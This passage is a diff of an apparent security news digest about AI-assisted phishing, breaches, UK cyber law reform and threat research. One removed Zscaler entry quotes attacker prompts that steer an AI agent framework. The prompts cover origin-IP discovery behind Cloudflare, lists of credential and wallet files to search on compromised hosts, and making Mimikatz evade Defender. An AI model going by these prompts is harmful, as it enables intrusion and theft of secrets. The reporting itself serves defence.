+A fake biotech conference complete with nationally known keynote speakers. A fraudulent invoice backed by an elaborate email conversation and an 11-page master service agreement. Artificial intelligence is helping cybercriminals manufacture the appearance of legitimacy – at a speed and scale that make traditional phishing warning signs increasingly unreliable.
+
+See Also: How Security Awareness Helps Protect Digital Identities
+
+In this episode of the "ISMG Security Report," Tiffany Wang examines how cybercriminals are using AI to create increasingly convincing lures for ransomware and business email compromise campaigns. Cybersecurity experts discuss how enterprises can adapt their defenses through phishing-resistant authentication, behavioral analytics and AI-assisted security controls, while giving employees better tools to identify and report suspicious activity.
+
+Phishing is nothing new, but AI is removing the imperfections that once helped people recognize it. And when deception becomes nearly indistinguishable from legitimate business communications, trust itself becomes part of the attack surface.
 
 ### [VIP passports exposed by Swiss cheese border security](https://www.theregister.com/security/2026/12/11/vip-passports-exposed-by-swiss-cheese-border-security/5316083)
 2026-12-11 · The Register Security
@@ -15621,8 +16397,8 @@ To explore all 10 failure modes and the GSF-Risk Framework, read the full Zero T
 
 The post Zero Trust Is Not Enough for AI Security: How Agents Fail Together appeared first on Check Point Research.
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Blog · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Threat Research · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -15679,8 +16455,8 @@ DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Threat Research · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Blog · Fortinet
 Evidence: first-party · 3 sources · full text
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
@@ -17133,54 +17909,6 @@ Silverfort: Post-quantum smartcard authentication: Four-step path for AD, Decemb
 
 The post Quantum readiness for identity: Find quantum-susceptible credentials, protect the logins you can’t replace yet appeared first on Silverfort.
 
-### [Nvidia blames ransomware gang's leak on third-party supplier](https://www.theregister.com/security/2026/12/10/nvidia-blames-ransomware-gangs-leak-on-third-party-supplier/5315739)
-2026-12-10 · The Register Security
-Evidence: press · single source · full text
-
-> “The majority of the Nvidia information presented by the threat actor is technical information originating from a third-party supplier’s environment,” a Nvidia spokesperson told...
-
-READ MORE
-
-Hargreaves Lansdown breach exposes investor details and holdings balances
-
-10 hours ago
-
-DoJ adds Megaspeed associate to Supermicro chip smuggling case
-
-1 day ago
-
-Fortra pulls Cobalt Strike licenses after suspected AI-powered intrusion
-
-1 day ago
-
-Korea’s national AI datacenter cracked through an insecure Nvidia driver
-
-2 days ago
-
-AI giants try to solve problem of too many agent standards by creating yet another standards group
-
-2 days ago
-
-Nvidia claims that most of the stolen data that ransomware criminals leaked on Tuesday came from a third-party supplier and doesn’t involve its customers or employees.
-
-“The majority of the Nvidia information presented by the threat actor is technical information originating from a third-party supplier’s environment,” a Nvidia spokesperson told The Register on Wednesday. “We have no indication that the threat actor possesses Nvidia customer or employee data.”
-
-The Nvidia spokesperson declined to identify the leaky supplier.
-
-REG AD
-
-A day earlier, ransomware-as-a-service operation The Gentlemen claimed it had posted “all Nvidia data” that affiliates allegedly stole in November. According to the extortionists, the files contained confidential engineering documents and other intellectual property, along with tens of thousands of emails.
-
-REG AD
-
-The data thieves also chastised the AI chipmaker for not notifying investors or federal regulators about the breach.
-
-“On November 17, 2026, I closely monitored the figures in your annual report and listened carefully to the NVIDIA 3rd Quarter FY27 Financial Results audio conference. Not a single word was mentioned about our incident,” The Gentlemen posted on X.
-
-Two weeks after The Gentlemen claimed to have hacked Nvidia, another ransomware operation – Inc Ransomware – claimed it stole about 650 GB of confidential information from the AI chipmaker.
-
-Nvidia has not confirmed a breach, nor that it is investigating Inc’s claims. ®
-
 ### [Fortra Confirms Cobalt Strike Disruption Was a Cyberattack](https://www.darkreading.com/cyberattacks-data-breaches/fortra-confirms-cobalt-strike-disruption-cyberattack)
 2026-12-09 · Dark Reading
 Evidence: press · 7 sources · no text
@@ -17364,14 +18092,6 @@ Evidence: first-party · single source · full text
 > During the attacks, the agentic framework exploited at least one zero-day vulnerability
 
 IntroductionIn November 2026, Zscaler ThreatLabz identified a campaign conducted by an unidentified Chinese-speaking threat actor. The threat actor utilized Cairn, an open source agentic offensive framework (AOF), along with the DeepSeek-Flash-Cyber AI model (which is not publicly available at the time of writing) to conduct widespread attacks. The attacks targeted over 50 organizations across diverse sectors, including government, cryptocurrency, aviation, and religion. During the attacks, the agentic framework exploited at least one zero-day vulnerability.The threat actor demonstrated operational stealth, an advanced understanding of web application vulnerability assessment, and knowledge of cryptocurrency trading platforms.In this blog post, we share a detailed analysis of the threat actor's operational playbooks, infrastructure, tools, as well as tactics, techniques, and procedures (TTPs). Key TakeawaysIn November 2026, ThreatLabz discovered an unidentified Chinese-speaking threat actor using agentic AI-assisted attacks to target more than 50 organizations, primarily in Taiwan and Southeast Asia.The campaign was active between September and November 2026, with dual objectives of cyber espionage and financial data theft.The threat actor leveraged Cairn, an open source agentic framework (AOF), configured with Claude Code as the harness, and utilized the DeepSeek-Flash-Cyber AI model through the official DeepSeek API. At the time of writing, this model is not publicly available.The threat actor demonstrated an advanced understanding of penetration testing methodology, particularly in assessing web application vulnerabilities.At least one of the vulnerabilities exploited by the AI agent was a zero-day vulnerability.The threat actor used the DeepSeek harness for AI-assisted malware and exploit development, including research into security software evasion and the development of custom tooling. The threat actor used compromised home network devices as residential proxies and Tor exit nodes to conceal the origin of the attacks.The threat actor's malware tooling included SNOWLIGHT and VSHELL, a custom malware development tool called Shellcode Pro, extensive research on EDR/AV evasion, and a customized version of Mimikatz designed to evade Windows Defender.Disposable email services, primarily from mail[.]tm, were used for account creation to gain authenticated access for further exploitation. This aligns with prior research on disposable email providers used by popular AOFs and models. Campaign Scope And TargetingDuring the initial phase of the campaign, the threat actor mainly targeted government agencies that perform core state and security functions across the Asia-Pacific region and the Americas. These included ministries of the interior, immigration, foreign affairs, and defense. The threat actor then expanded the scope of the campaign, conducting reconnaissance and probing organizations worldwide.The threat actor primarily specified RCE as the primary objective for Cairn agents. In some cases, the threat actor specifically stated that agents should fulfill goals only after achieving RCE. Read-only access, insecure direct object references (IDOR), and dumping rows from databases did not fulfill the campaign goals. The figure below illustrates the geographic and industry distributions of organizations targeted during the campaign.Figure 1: Distribution of organizations targeted using the Cairn AI framework and their industry verticals.Later in the campaign, the threat actor pivoted to target cryptocurrency exchanges and crypto trading bots for financial gain, for example, providing a goal to the agent of earning 200,000 USDT (approximately $200,000 USD). AI Framework And Execution EnvironmentCairn allows an operator to define an origin and a goal, then uses multiple iterations of facts and intents to reach the goal. It uses a shared blackboard architecture and allows the operator to inject hints during the course of execution. These hints can be used by the operator to steer the AI-assisted attacks. ThreatLabz gained visibility into the complete logs of intent, facts, and hints for each offensive security operation conducted by this threat actor.The threat actor’s execution environment included the following components:AI harness: Cairn was configured to use Claude Code as a harness. The threat actor also had a development environment that was configured to use the DeepSeek harness to generate payloads, conduct vulnerability research, and develop evasion techniques against various endpoint detection and response (EDR) and antivirus (AV) solutions.AI model: Cairn was configured to use the DeepSeek-Flash-Cyber AI model. Observed Attack Activity Our investigation indicated that the threat actor successfully compromised multiple organizations across multiple countries. We document some of these attacks below.RCE on a semiconductor manufacturerIn one attack, the threat actor targeted web applications associated with major semiconductor companies in East Asia. They uncovered an unauthenticated arbitrary file read vulnerability that they exploited to exfiltrate application binaries from the server. Decompilation of the retrieved binaries revealed a file upload route that lacked file type and extension validation. Further analysis of the decompiled code revealed the exact filesystem storage path and the public URL used to render uploaded assets. The threat actor leveraged these findings to deploy a custom web shell and achieve RCE.RCE on a Ministry of Home Affairs system in Southeast AsiaThe threat actor identified an endpoint that enabled the creation of new accounts on the system. Using a newly created account’s JSON Web Token (JWT), the threat actor identified and exploited a broken access control vulnerability in an administrative API to obtain administrative privileges.The threat actor then leveraged those administrative privileges to identify a route oracle that allowed them to discover additional routes slug by slug. Using this approach, the threat actor identified administrative file upload routes that preserved file extensions, allowing them to upload a PHP web shell. The threat actor then identified a means to retrieve the randomized uploaded file name and a route that rendered the uploaded file. As a result, the threat actor achieved RCE as NT AUTHORITY\SYSTEM. Data theft from a government personnel management system in East AsiaThe threat actor was able to leverage a known, years-old exploit to log in as any user on the system, given the user's ID. The threat actor discovered numerous other attack primitives, such as leaking password hashes and predicting a user's temporary password after a password reset. The threat actor then found an endpoint with missing authorization checks that could grant roles to users, and utilized this endpoint to escalate the privileges of a low-privileged user to those of an administrator. Thereafter, the attacker was able to access the system's database after identifying an SQL injection vulnerability in an administrative endpoint.Data theft from an immigration department’s application management systemThe threat actor discovered an API key that allowed for the creation of low privileged users. The threat actor then identified that the system’s Cloud Firestore database allowed any authenticated user to directly modify the database. The threat actor leveraged this vulnerability to obtain administrative access to the system. The attacker was then able to access documents, settings, and private applications stored on the server.RCE on a Power BI report serverThe threat actor was observed using administrative credentials obtained through other means. Notably, while Cairn was exploring various avenues of access, the threat actor discovered a zero-day vulnerability in the Power BI report server, which allowed the threat actor to leak the ASP.NET machine key. Cairn subsequently forged a __VIEWSTATE payload against the server to obtain RCE.RCE on a telecom HR portalThe threat actor self-registered for a low-privileged account on a human resources (HR) portal and performed enumeration of authenticated endpoints. The threat actor then discovered access to administrative Supabase Studio API endpoints due to the lack of authorization checks. Through this access, the attacker could issue SQL queries through the supabase_admin account and used Postgres' COPY ... TO PROGRAM to achieve code execution as the Postgres user on the system.AI-assisted vulnerability research on ARTEXThe threat actor tasked Cairn to research and discover pre-authentication RCE bugs in ARTEX v0.3.15. They provided Cairn with ARTEX’s source code and a local instance for testing. Two public instances of ARTEX were also provided as read-only probing targets. We were unable to determine if these two public instances were owned by the attacker or operated by other threat actors.In October 2026, ThreatLabz published research on a separate AI-assisted campaign in which the threat actor used ARTEX to target organizations around the world.Other notable targetsThe threat actor also targeted the following organizations and systems:Government ministries worldwideA private development contract firm used by a targeted airline, to gain access to its InFlight Exchange systemA VPN provider’s control planeA country’s import and export control systemsA system belonging to a Buddhist organizationA Raspberry Pi server in Germany for use as a residential proxy AI Prompt AnalysisThreatLabz analyzed the prompts used by the threat actor to guide the AI-assisted attacks and identified several repeatable operational playbooks. Based on our analysis, the threat actor extensively studied the targets by conducting reconnaissance and took extra care to maintain operational stealth.Operational stealthThe threat actor included the following restrictions in the "rules of engagement" to minimize the likelihood of detection by security products such as web application firewalls (WAFs).Examples of these prompts are shown below. For clarity, the prompts that were written in simplified Chinese have been translated to English.Operator: DDoS attacks, stress testing, and high-concurrency requests are prohibited. Limit traffic to ≤2 requests per second (rps) per host. Password spraying and brute-force attacks are forbidden (for default credentials, test no more than 3 combinations per account).Operator: Destructive write operations are prohibited: do not modify configurations, delete data, or change the passwords of actual users. If a write operation is necessary, first verify permissions using harmless parameters.Operator: Read-only until an execution path is proven; no destructive writes, no dropping tables, no deleting files, no touching user funds or contracts on-chain.Operator: When testing upload endpoints, use only single, small-sized probe files (perform a HEAD/OPTIONS request first, followed by a single multipart upload); concurrent requests or full-package uploads are strictly prohibited.Operator: STOP TRIGGERING REAL EMAIL: do NOT drive password-reset / 'send verification code' / magic-link flows against real [redacted] mailboxes.Each such request sends a real OTP email to the target organisation and burns OPSEC. No mailbox/IMAP/webmail password guessing, no reset-based code harvesting.Cloudflare bypass and origin discoveryFor targets behind Cloudflare, the threat actor prioritized discovering the target’s origin IP. In certain cases, they prompted the AI to abandon the operation altogether if the origin IP could not be discovered.Examples of these prompts are shown below.Operator: For CF bypass, use residential proxy/real browser first; do not use headless naked running (it will be blocked directly)Operator: Endpoint: https://fofa.info/api/v1/search/all?key=[KEY]&qbase64=[base64(query)]&size=200&fields=host,ip,port,domain,title,server,protocol,icp,asn,org,cert&page=[n]Useful shapes: domain="[host]", cert="[host]", cert="[cert CN]", ip="[ip]", icon_hash="[hash]", body="[unique string from the dapp bundle]", title="[panel title]".Most of these dapps sit behind Cloudflare - the origin is found by cert pivots (the origin often presents the same cert or a Let's Encrypt cert for the same domain), by favicon hash, or by an A record that is not Cloudflare. Skip a host if no origin is reachable; do not waste a cycle on the CDN.Operator: CLOUDFLARE-ONLY HOSTS ARE DEAD ENDS, DO NOT RETRY THEM. Rule: if every A/AAAA record is a Cloudflare/ESA/CDN edge and no origin IP was found via cert=/icon_hash=/ip= pivots, mark the host 'cf-only, no origin' in one line and move on. Do not spend more than one cycle on such a host.Operator: For assets behind a CDN/WAF (e.g., Cloudflare, Akamai, Vercel, AWS CloudFront), these are considered entry points rather than the target hosts; you must identify the origin server before proceeding.Attacks targeting crypto trading platformsFor most attacks targeting crypto trading platforms, the threat actor specifically added instructions to focus only on accounts with a minimum balance of 200,000 USDT, as shown below. Operator: Target: 200K USDT. Must involve accessible on-chain funds or the acquisition of private keys; unauthorized API access or data exfiltration does not count as a successful exploit.The threat actor used Dune Analytics, DexScreener, and GeckoTerminal for target discovery based on pre-defined criteria. In each case, they explicitly stated that the goal was not merely to achieve RCE but to gain access to private keys and mnemonics. In one case, they explicitly prompted the AI to exclude Chinese targets. They also included instructions to prevent the AI from attempting to crack the underlying cryptographic primitives to avoid wasting compute cycles.Below are a few notable examples of these prompts.Operator: Criteria (must be met at the same time): 1. Have its own token contract and real liquidity; 2. The website has a login/backend/API and is self-built (not SaaS); 3. The business includes recharge/withdrawal/pledge/exchange (indicate that there is a wallet)Operator: Discovery path: Check the official website of the project from the popular tokens on the chain (DexScreener token-profiles / GeckoTerminal / Contract socials), and then use the official website domain name: /admin, /api/admin/*, verify-otp, upload, backup, .env, Git, Docker API; focus on finding PRIVATE_KEY / MNEMONIC / KEYSTORE in the server .env / config / DB.Operator: Any ECDSA/signature key recovery proposals (nonce reuse, r-value duplication, Lattice, weak random numbers, etc.) are prohibited. It has been judged to be unfeasible. Do not propose and do not consume computing power.Operator: ONCE YOU HAVE COMMAND OUTPUT (id/hostname), search the host for keys: /root /home /opt /var/www .env config.php wp-config.php settings.py, *.pem *.key *.json keystore, wallet.dat, DB dumps, systemd units and docker-compose for wallet/signer services, localhost-only ports (geth/bitcoind/electrum/signer/HSM), redis/mysql with wallet tables.Operator: Keep: non-Chinese targets only; ignore top-20 exchanges; max 2 passes per host unless a shell is close.Time-bound attacks and dynamic scope expansionThe threat actor added prompts to address scenarios in which an agentic AI system reaches a dead end during an attack. These prompts imposed time limits on operations and directed the system to pivot to new targets using FOFA search queries, as shown below.Operator: If no substantive progress is made on a specific target within 45 minutes, document the obstacles encountered and move on to a different target; do not linger unnecessarily.Operator: Do not conclude an assessment by claiming that a target is "unreachable," "a dead end," or "fully exhausted." If a specific host proves impenetrable, pivot by targeting a different host, altering your digital fingerprint, or expanding the scope via new FOFA search queries, rather than repeatedly auditing the same target.Fallback to SNOWLIGHT and VSHELLOn some targets, the threat actor instructed the agent to deploy the Linux-based dropper, SNOWLIGHT, by running a curl command and executing the received Bash script on the compromised host, as shown below. AI-Assisted Research And DevelopmentThreatLabz gained valuable insights into the threat actor's development environment and use of the DeepSeek harness to conduct AI-assisted cybersecurity research. Below are a few notable examples.Custom Mimikatz for Windows Defender evasionThe threat actor utilized AI to iteratively modify and build Mimikatz, testing each iteration against Windows Defender with the primary goal of evasion. The threat actor prompted DeepSeek as follows:Without sacrificing functionality or using packing or encoding, prevent the native EXE and pe2shc shellcode from being statically detected by Defender as HackTool:Win32/Mimikatz.DThe agent was observed iterating and making progress toward this goal, automatically renaming strings, changing compilation options, and splitting the binary into parts.Custom malware builder: Shellcode Loader ProThe threat actor was also observed developing, or building upon, a custom malware builder called Shellcode Loader Pro Generator v1.9.1. This builder appears to be designed to create a DLL sideloading package that uses the legitimate javaw.exe alongside a malicious jli.dll library and a payload file named carpad.log. It offers various built-in options, including XOR encryption, anti-debugging, anti-sandbox checks, Symantec Anti-Virus evasion, persistence, and string obfuscation.AI-assisted phishing developmentThe threat actor utilized the DeepSeek harness to develop phishing kits, creating workspaces such as phishing development refactor and phishing development review. In one instance, the threat actor was observed developing a phishing document template titled Statement Regarding Consular Protection_Addressed to the Department of Foreign Affairs of the Philippines_Template.docx, suggesting that the Philippines was a potential target.IMEI-based mobile device surveillanceThe threat actor utilized a custom International Mobile Equipment Identity (IMEI) surveillance dashboard titled IMEI 轨迹. This dashboard allowed the threat actor to query the location history of a mobile device using its IMEI for a specified date range. The dashboard also supported mobile device profiling. To the best of our knowledge, this was a custom tool or service that is not publicly available. Threat Actor InfrastructureThe figure below illustrates the threat actor’s infrastructure, based on our analysis of prompts and scripts.Figure 2: Architectural of threat actor’s infrastructure used in this campaign. Threat AttributionThreatLabz attributes this campaign with high confidence to a Chinese-speaking threat actor based on the extensive use of Simplified Chinese in prompts, the custom tooling in the threat actor's development environment, the use of FOFA (a Chinese internet asset search engine), and the significant concentration of targets in East Asia and Southeast Asia.While we do not attribute this threat actor to a known intrusion set, the observed tactics, techniques, and procedures (TTPs) overlap with those of UNC5174. UNC5174 is known to utilize SNOWLIGHT and VSHELL, both of which were used in this campaign. The download URL used to deploy SNOWLIGHT closely resembles the URLs used in a 2025 UNC5174 campaign, as reported by Sysdig. However, the use of SNOWLIGHT and VSHELL may not be exclusive to UNC5174. Additionally, while UNC5174 is known for targeting internet-facing applications, the shell script used to download SNOWLIGHT onto compromised systems is also very similar to the downloader script used in an e-commerce phishing campaign in 2025. ConclusionIn this campaign, a Chinese-speaking threat actor weaponized Cairn, an open source agentic offensive framework (AOF), to carry out large-scale global attacks with dual motives: cyber espionage and financial data theft. In-depth reconnaissance, well-studied targets, expertise in penetration testing, and operational stealth combined with the use of Cairn, allowed the threat actor to successfully carry out attacks at scale. The framework was even able to discover and exploit a zero-day vulnerability.To defend against AI-assisted attacks, organizations should adopt a Zero Trust architecture that minimizes internet exposure and enforces least-privilege access. Zscaler CoverageZscaler’s multilayered cloud security platform detects indicators related to this campaign at various levels with the following threat names:Shell.Downloader.SnowlightShell.Downloader.VShell Indicators Of Compromise (IOCs)Host indicatorsSHA256Description5cbd8c7c0e461950b4c5570f190abb92b957ed57b88a6ac7bbf2a2280f5b1a87SNOWLIGHT8d7ac70542daeb27de4dd74ab606ccae3365fe619fbec42924f6d7ba44f50363VSHELL Network indicatorsIndicatorDescription170.205.30[.]211Cairn serverasdqwe.faoiai68[.]xyzSNOWLIGHT / VSHELL staging and C2 server170.205.31[.]53SNOWLIGHT / VSHELL staging and C2 server
-
-### [Hargreaves Lansdown breach exposes investor details and holdings balances](https://www.theregister.com/security/2026/12/09/hargreaves-lansdown-breach-exposes-investor-details-and-holdings-balances/5315649)
-2026-12-09 · The Register Security
-Evidence: press · single source · full text
-
-> " "We have found no evidence of any ongoing unauthorised access, have put in place further protections, and have notified the relevant authorities," the notification added
-
-Hargreaves Lansdown has warned clients that intruders stole personal and financial information, but says their money and investments are safe. In a notification seen by The Register, the investment platform said it had investigated with support from cybersecurity specialists and the incident "has been contained and resolved." "We have found no evidence of any ongoing unauthorised access, have put in place further protections, and have notified the relevant authorities," the notification added. Hargreaves Lansdown has not disclosed how many clients were affected or how the intruders gained access. The stolen information included names, dates of birth, National Insurance numbers, contact details, and account information such as holdings balances, according to the email. Reports suggest the attack may have stemmed from miscreants targeting the company's AI chatbot, although the company has not confirmed this. Hargreaves Lansdown said it had found no evidence that intruders obtained bank account details, copies of identity documents, passwords, or Secure Numbers used for authentication. "Client money and investments are safe," the email added. Hargreaves Lansdown advised those affected to remain vigilant to phishing attempts and to question messages claiming to come from the company, especially those that quote personal information which may have been stolen. Stolen personal details can make phishing messages more convincing by giving scammers information victims expect only the company to know. UK clients were offered free access to TransUnion's TrueIdentity credit and identity monitoring service. As of June 2026, Hargreaves Lansdown reported more than 2.2 million private investor clients on its books, managing £205 billion in assets. The Register contacted Hargreaves Lansdown for more information, but it did not immediately respond. ®
 
 ### [How Agentic AI Is Changing the Healthcare Cyberthreat Landscape](https://unit42.paloaltonetworks.com/agentic-ai-healthcare-landscape/)
 2026-12-09 · Palo Alto Unit 42 · Palo Alto Networks
@@ -18556,14 +19276,6 @@ Despite its wide targeting and what one US government advisory called “operati
 ### [Booz Allen Hamilton (BAH) Finds Six Models Can Autonomously Attack Networks](https://news.google.com/rss/articles/CBMi0AFBVV95cUxQNTZpTjNLQjAzQXVyMTlGb1NLQkg0cjZUVG9XeEFTZGNFQ1lsVWlHbS1SQnpTeTNBTHJfb3Y4OEkweGk0WWlKSVFsRzFJcWtYdmpjeGhfS1p3eHBUdjNmMkpqQ2J4cGtyQlBpUnZZazlVWmlUSVNnWjhMZzVGZHZVdE44WGRGNXhnZGpPa0o0UkRSeDJ2VFhzWWZQNE9wZld2NmloUldjQk1KR0JRM3RWT3dLSnhzUUdBRS1GdFQyR1ZwWHJYeWNXZERTTnBWM3Rf?oc=5)
 2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
-
-### [UK plans new powers to keep suspected hackers on a tight leash](https://www.theregister.com/security/2026/12/09/uk-plans-new-powers-to-keep-suspected-hackers-on-a-tight-leash/5315534)
-2026-12-09 · The Register Security
-Evidence: press · 2 sources · full text
-
-> The broader plan brings together key pieces of government guidance on cybersecurity matters, and encompasses previously announced measures including the ban on ransom payments...
-
-The UK government plans to introduce cyber risk orders (CROs) that would restrict activities of suspected hackers while they are under investigation, aiming to prevent further criminal offending. The CROs, initially teased in the King's Speech earlier this year, were confirmed on Wednesday as part of multiple proposed Computer Misuse Act (CMA) reforms outlined in the UK's new National Cyber Action Plan. The government pitched the plan as a first-of-its-kind centralized guide for key cybersecurity advice and tools. Paul Foster, head of the National Crime Agency's National Cyber Crime Unit, said in July that such orders could have helped officers investigating the Transport for London attackers restrict their activities and prevent further offenses. He likened them to the existing sexual risk orders, which in the UK can be slapped on suspected sex offenders, imposing restrictions on various activities, including internet and device use, visiting specific locations, overseas travel, and more. Foster said existing powers leave gaps: serious crime prevention orders cannot be imposed on under-18s, and some CMA offenses do not meet the serious-crime criteria. One of the TfL attackers, Thala Jubair, was previously investigated for his role in the cybercrime group Lapsus$. Under the age of 18 at the time, he was handed an 18-month youth rehabilitation order, which included a ban on using a VPN, but he quickly began reoffending. Fellow Lapsus$ member Arion Kurtaj, who last month pleaded guilty to hacking Rockstar Games and leaking footage of flagship title Grand Theft Auto VI years before its release, is another young cybercriminal known for reoffending. After he was placed under police protection at a hotel for breaching bail conditions related to different offenses, he infamously broke into Rockstar Games' systems from that hotel using an Amazon Fire Stick connected to a Bluetooth keyboard and mouse. Additionally, CROs could have enabled an earlier arrest of Owen Flowers, the other convicted TfL attacker, based on intelligence provided to the UK by Australia and the US, Foster said. Others, however, are less convinced that CROs will have the desired effect. Jake Moore, global cybersecurity advisor at ESET and former computer forensics expert at Dorset Police, likened CROs to antisocial behavior orders (ASBOs), antiquated measures to prevent people from harassing, distressing, or alarming communities. "It's highly unlikely cyber risk orders will deter serious hackers," he said. "We've seen with ASBOs that repeat offenses continue, especially for young people. "We need to solve the problem at the root and that means making it harder for cybercriminals to breach our businesses and offering more opportunities in the UK for people with an interest in technology and security. Let's recruit them to be part of our future cyber defences instead." The full details about how CROs will work are set to be revealed later today when security minister Dan Jarvis officially unveils the National Cyber Action Plan at an event in London. The introduction of CROs will form part of the wider and long-awaited reforms to the CMA. In the full National Cyber Action Plan document published today, the government committed to increasing sentences for certain types of cyber offenses and expanding data retention powers for law enforcement. The proposed reforms also include a statutory defense for legitimate security research, addressing the risk of prosecution for activities that would otherwise breach the CMA. Introducing a protection for researchers like this was one of the core tenets of CMA reform, and Jarvis committed to exploring it in December 2025. The reforms are expected to be delivered as part of a National Security Bill, which will enter Parliament next year. The broader plan brings together key pieces of government guidance on cybersecurity matters, and encompasses previously announced measures including the ban on ransom payments made by public sector and critical national infrastructure organizations, which was announced last week. Jarvis is expected to say at the launch event that the plan's publication comes "at a time of national reckoning," a reference to the recent spate of AI-assisted cyberattacks across the globe, including the one that affected the UK's Department for Work and Pensions. "AI is exposing chronic vulnerabilities that have existed for far too long," Jarvis will say. "Those vulnerabilities are not fixed through greater guardrails on AI alone. "They are fixed through driving up our collective cyber standards, across government and industry, to make us a much harder target for those who seek to do us harm." The plan also includes the UK's Cyber Shield, an agentic cyber defense capability expected to roll out over the course of five years. The government has earmarked an initial £60 million for this project, the remit of which, as outlined by the NCSC in July, is to develop cyber defense solutions that "scale and execute at the pace we need." The plan also announces funding for a new AI Cyber Security Centre of Excellence based in Manchester, which will develop national expertise on AI cyber threats, alongside £2.5 billion over four years for the Ministry of Defence's cyber capabilities. The government states in the plan that it will "take a more assertive posture against malicious cyber actors," imposing "meaningful costs against state and non-state actors who threaten the UK in cyberspace." It vowed to strengthen and scale up the UK's offensive cyber capacity, led by the UK's largely secretive offensive security unit, the National Cyber Force (NCF). Created in 2020 as a successor to the National Offensive Cyber Programme, the NCF is responsible for carrying out offensive cyber operations against targets overseas, including those that disrupt and destroy adversarial data and systems. The NCF will receive part of this new £2.5 billion funding, to be delivered over four years. So too will the Defence Cyber and Electromagnetic Force, which combines military capabilities to counter threats across the electromagnetic spectrum. The Defence Cyber and Electromagnetic Force sits within Cyber and Specialist Operations Command (CSOC), while the NCF's commander reports jointly to CSOC's commander and the director of GCHQ. Other measures include shaping international norms around the responsible use of cyber power. The NCF published a document in 2023, Responsible Cyber Power in Practice, that explains how the UK conducts itself in offensive operations, in line with international law and ethical guardrails. Going further, the UK will deliver the Pall Mall Process Industry Guidelines, which center around the irresponsible use of spyware, and push for increased adoption of the Pall Mall Process Code of Practice for States. ®
 
 ### [He Was Trapped in a Scam Compound. Now He’s an Award-Winning Scam Fighter](https://www.wired.com/story/he-was-trapped-in-a-scam-compound-now-hes-an-award-winning-scam-fighter/)
 2026-12-09 · Wired Security
@@ -29445,10 +30157,6 @@ Post-Quantum Cryptography Initiative – Cybersecurity & Infrastructure Security
 
 Joint Statement on Recent Advances in Cryptographic and Cybersecurity Capabilities – Cybersecurity & Infrastructure Security Agency (CISA)
 
-### [Hugging Face Kills 3,500 Pages Pushing Fake Game Cheats](https://www.darkreading.com/cyber-risk/hugging-face-kills-3500-pages-fake-game-cheats)
-2026-12-02 · Dark Reading
-Evidence: press · single source · no text
-
 ### [The US Government Waged a ‘Campaign of Terror’ in Minnesota](https://www.wired.com/story/the-us-government-waged-a-campaign-of-terror-in-minnesota/)
 2026-12-02 · Wired Security
 Evidence: press · single source · full text
@@ -29516,10 +30224,6 @@ Want to hear your company in the show?
 N2K CyberWire helps you reach the industry’s most influential leaders and operators, while building visibility, authority, and connectivity across the cybersecurity community. Learn more at ⁠sponsor.thecyberwire.com⁠.
 
 The CyberWire is a production of N2K Networks, your source for strategic workforce intelligence. © N2K Networks, Inc.
-
-### [Fast but Noisy CyberStrikeAI-Assisted Attack Hits ISP](https://www.darkreading.com/vulnerabilities-threats/fast-but-noisy-cyberstrikeai-attack-isp)
-2026-12-02 · Dark Reading
-Evidence: press · single source · no text
 
 ### [DevGating PyPI Malware Hides Until it Reaches Developers](https://www.infosecurity-magazine.com/news/devgating-pypi-malware-devs/)
 2026-12-02 · Infosecurity Magazine
@@ -31058,466 +31762,6 @@ Shellcode for creating a minidump-file (.dmp) of lsass.exe – lassehauballe
 Ghost in the PPL Part 1: BYOVDLL – SCRT Team Blog
 
 Ghost in the PPL Part 2: From BYOVDLL to Arbitrary Code Execution in LSASS – SCRT Team Blog
-
-### [Threat actors use AI-assisted framework to target Linux systems](https://www.microsoft.com/en-us/security/blog/2026/12/01/threat-actors-use-ai-assisted-framework-to-target-linux-systems-cyberstrike/)
-2026-12-01 · Microsoft Security Blog · Microsoft Security
-Evidence: first-party · single source · full text
-
-> These timings cover observed activity only, not any preparation before the first event
-
-In this article
-
-Inside the CyberStrikeAI-linked ISP intrusion
-
-Enterprise-data access within minutes
-
-Similar operating patterns in seven other intrusions
-
-Why it matters
-
-Mitigation and protection guidance
-
-References
-
-Learn more
-
-Microsoft investigated an intrusion at an internet service provider where rapid, adaptive activity across Linux systems was consistent with AI-assisted orchestration. Microsoft also linked infrastructure used in the operation to an instance of CyberStrikeAI. About seven minutes after the first recovered command, the operation queried subscriber records; within 13 minutes, it uploaded PHP shells to three peer servers, and it later configured an internal relay after direct outbound connections failed.
-
-Endpoint telemetry confirms commands, processes, file operations, database queries, and specific transport events, and while Microsoft assesses that AI capabilities assisted portions of the operation, the evidence does not establish complete autonomy or a continuous end-to-end command-and-control session.
-
-Beyond the ISP intrusion, Microsoft has observed seven additional intrusions that share a common task-ID naming and shell command patterns along with high-tempo, iterative tradecraft. Microsoft assesses that these intrusions were driven by AI-enabled offensive tooling; however, Microsoft could not link them to a known AI console, and no shared infrastructure has been identified.
-
